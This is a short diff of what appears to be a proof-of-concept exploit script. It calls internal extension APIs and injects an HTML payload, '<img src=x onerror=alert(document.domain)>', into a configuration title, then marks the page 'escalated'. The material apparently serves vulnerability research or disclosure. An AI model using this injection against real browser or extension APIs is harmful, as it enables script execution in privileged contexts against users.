@@ -16,7 +16,7 @@ function call(api,args){
 }
 (async function(){
   var reg=await call('.connect_api_client_v1',[]);
-  var cfg=await call('extension.configure',[{title:'<img src=x onerror=alert(document.domain)>'}]);
+  var cfg=await call('extension.configure',[{type:'panel',title:'<img src=x onerror=alert(document.domain)>'}]);
   document.getElementById('out').textContent=JSON.stringify(cfg);
   document.title='escalated';
 })();
